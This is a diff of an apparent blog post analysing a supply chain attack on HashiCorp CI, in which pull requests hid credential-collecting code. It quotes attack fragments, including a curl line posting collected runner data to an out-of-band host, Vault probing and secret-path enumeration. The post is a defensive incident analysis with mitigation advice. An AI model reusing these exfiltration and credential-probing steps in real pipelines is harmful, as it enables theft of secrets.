@@ -4,7 +4,7 @@ title: "Hiding in Plain Sight: A Supply Chain Attack on HashiCorp"
 tags: security supply-chain github-actions
 ---
 
-On December 5, 2026, a HashiCorp automation account went rogue. It began creating branches and opening pull requests across several repositories, from supporting tools and Terraform providers to Vault. From the pull request title and description, the changes looked like routine CI maintenance. When you follow the trail and put it together, the commits reveal code collecting runner information, searching for credentials, and eventually testing an identity path into HashiCorp's internal Vault service.
+On December 5, 2026, a HashiCorp automation account began creating branches and opening pull requests across several repositories, including supporting tools, Terraform providers, and Vault. The titles and descriptions made the changes look like routine CI maintenance. Taken together, the commits show code collecting runner information, searching for credentials, and testing whether an identity could reach HashiCorp's internal Vault service.
 
 ## Early Reconnaissance
 
@@ -25,7 +25,7 @@ runs:
         terraform_version: '1.14.8'
 ```
 
-The step gathered the job name, repository, branch reference, and every environment variable available to the process, then tried to send that information to an external service. Because environment variables can contain tokens and credentials, this went beyond a routine diagnostic. The final `true` also let the step succeed even if the request failed. The pull request, titled `ci: probe acceptance matrix`, was framed as a way to troubleshoot provider matrix configuration and was closed shortly afterward. A legitimate matrix check might report tool versions or test settings, but it wouldn't need the runner's entire environment.
+The step gathered the job name, repository, branch reference, and every environment variable available to the process, then tried to send that information to an external service. Environment variables can contain tokens and credentials, so this went well beyond a routine diagnostic. The final `true` let the step succeed even if the request failed. The pull request, titled `ci: probe acceptance matrix`, was presented as a way to troubleshoot provider matrix configuration and was closed shortly afterward. A matrix check might report tool versions or test settings; it has no reason to upload the runner's entire environment.
 
 The HCP Terraform provider saw a similar change, this time using a Go `init()` function:
 
@@ -51,7 +51,7 @@ func init() {
 }
 ```
 
-The cool thing about this TTP is that the composite action runs when a workflow calls it, whereas a Go `init()` function executes automatically when its package is initialized. Simply loading the package during a build or test triggered the collection without any explicit call to the suspicious function. Both changes are designed to learn what was available inside HashiCorp's automation environments. The next one targeted Vault directly.
+The composite action runs when a workflow calls it. A Go `init()` function runs automatically when its package is initialized, so simply loading the package during a build or test triggered collection without an explicit call to the suspicious function. Both changes were designed to learn what was available inside HashiCorp's automation environments. The next change targeted Vault.
 
 ## The Pivot
 
@@ -112,15 +112,15 @@ jobs:
           curl -s -m 60 -X POST "$OOB/full" --data-binary @"$D" >/dev/null 2>&1
 ```
 
-Three settings are especially revealing:
+Three settings stand out:
 
-1. **The branch trigger.** A push to a branch matching `probe-6518-*` could start the job, assuming the actor had permission to push it. For the people in the back, a narrow branch pattern is not a security boundary by itself.
-2. **`id-token: write`.** The job could request a GitHub OIDC identity token. That token could potentially be exchanged for a Vault token if Vault trusted the workflow identity.
-3. **The self-hosted runner.** The job ran on organization-managed infrastructure, where internal network access could make it more valuable than an isolated public runner.
+1. A push to a branch matching `probe-6518-*` could start the job, assuming the actor had permission to push it. A narrow branch pattern is not a security boundary by itself.
+2. With `id-token: write`, the job could request a GitHub OIDC identity token. If Vault trusted the workflow identity, it could issue a Vault token in response.
+3. The job ran on an organization-managed self-hosted runner. Its internal network access could make it more valuable than an isolated public runner.
 
 ### What the Workflow Actually Did
 
-The script began by recording details about its repository, ref, actor, run, and runner (look familiar?). It then checked whether the runner could reach HashiCorp's internal Vault service:
+As in the earlier probes, the script recorded details about its repository, ref, actor, run, and runner. It then checked whether the runner could reach HashiCorp's internal Vault service:
 
 ```bash
 D=/tmp/p6518.txt
@@ -133,7 +133,7 @@ curl -sk -m 10 -o /dev/null -w 'health=%{http_code}\n' \
 
 Next, it requested a GitHub OIDC token for the audience `ci-vault.hashicorp.services` and inspected claims describing the workflow identity, including the repository, ref, workflow, actor, and event. Vault can use those claims when deciding whether to trust a workflow.
 
-It then tried candidate roles against Vault's GitHub JWT authentication integration—the key pivot in the workflow. A GitHub OIDC token is **not** automatically a Vault credential: Vault must first accept the identity, and any token it issues remains limited by the role's policies.
+It then tried candidate roles against Vault's GitHub JWT authentication integration. A GitHub OIDC token is **not** automatically a Vault credential: Vault must accept the identity first, and any token it issues remains limited by the role's policies.
 
 If authentication succeeded, the workflow was set up to explore what the resulting Vault token could access. Because it used `set +e`, failed checks wouldn't necessarily stop the job; regardless, it went on to try to send its findings to an external destination. A green workflow status, then, wouldn't prove the activity was harmless.
 
@@ -227,7 +227,7 @@ for p in ['/v1/sys/internal/ui/mounts', '/v1/aws/roles', '/v1/azure/roles',
     show('EXPLORE ' + p, s, b, 4000)
 ```
 
-Obviously, this wasn't a documentation check. The script was designed to discover what the authenticated identity could see and collect whatever its policies allowed. That intent is clear from the workflow, but the code alone can't tell us whether Vault accepted the login or whether any secret was exposed.
+This was not a documentation check. The script was designed to find what the authenticated identity could see and collect whatever its policies allowed. The workflow makes that intent clear, but the code alone cannot tell us whether Vault accepted the login or whether any secret was exposed.
 
 ## AzureRM Terraform Provider
 
@@ -288,13 +288,13 @@ func init() {
 }
 ```
 
-Rather than dumping the entire environment, the code selected cloud authentication variables, proxy settings, and GitHub Actions OIDC values. It also tried to read temporary files named `client-id`, `client-secret`, and `oidc-token.jwt` from the runner's workspace.
+The code selected cloud authentication variables, proxy settings, and GitHub Actions OIDC values instead of dumping the entire environment. It also tried to read temporary files named `client-id`, `client-secret`, and `oidc-token.jwt` from the runner's workspace.
 
 The original code tried to send those values to external endpoints and printed an encoded copy to the workflow logs, creating another place the collected information could appear even if the outbound requests failed.
 
 ## How the Pieces Fit Together
 
-Viewed together, the changes form a recognizable sequence:
+Together, the changes suggest a sequence:
 
 ```text
 Repository probes
@@ -314,19 +314,19 @@ Additional credential targeting
   |-- AzureRM provider: cloud variables and temporary files
 ```
 
-The code shows an intended path from using legitimate automation to reach environments and identities into pivoting the internal systems.
+The commits suggest an attempt to use ordinary automation workflows to reach runner environments and identities, then test access to internal systems.
 
 ## Takeaways
 
-A few practical lessons from this attack are:
+A few lessons stand out:
 
-- **Treat automation changes as executable code.** Review composite actions, package initialization, and workflow scripts as carefully as application code. A helpful pull request description doesn't make an environment dump safe.
-- **Keep OIDC trust narrow.** Restrict Vault authentication to the expected repository, ref, event, and workflow. Arbitrary branches shouldn't inherit production access.
-- **Separate untrusted work from privileged runners.** Self-hosted runners with internal access shouldn't be available to untrusted changes. Prefer isolated, short-lived runners where possible.
-- **Grant the minimum permissions.** Only jobs that need federation should receive `id-token: write`, and Vault policies should expose only what the job needs.
-- **Watch the data flow.** Unexpected outbound requests, OIDC token issuance, Vault logins, and secret listing activity are especially concerning when they happen together.
+- Treat automation changes as executable code. Review composite actions, package initialization, and workflow scripts as carefully as application code. A reassuring pull request description does not make an environment dump safe.
+- Keep OIDC trust narrow. Restrict Vault authentication to the expected repository, ref, event, and workflow. Arbitrary branches should not inherit production access.
+- Keep untrusted work off privileged runners. Self-hosted runners with internal access should not run untrusted changes. Use isolated, short-lived runners where possible.
+- Grant only the permissions a job needs. Reserve `id-token: write` for jobs that need federation, and limit Vault policies to the required access.
+- Watch where the data goes. Unexpected outbound requests, OIDC token issuance, Vault logins, and secret-listing activity are especially concerning when they happen together.
 
-I hope this was an interesting read! These supply chain techniques always fascinate me. What stands out isn't a new exploit technique, but the way familiar automation features were combined beneath the cover of routine CI maintenance in plain sight.
+The technique relies on familiar automation features. What made the changes easy to miss was how routine the CI maintenance looked in the pull requests.
 
 ---
 
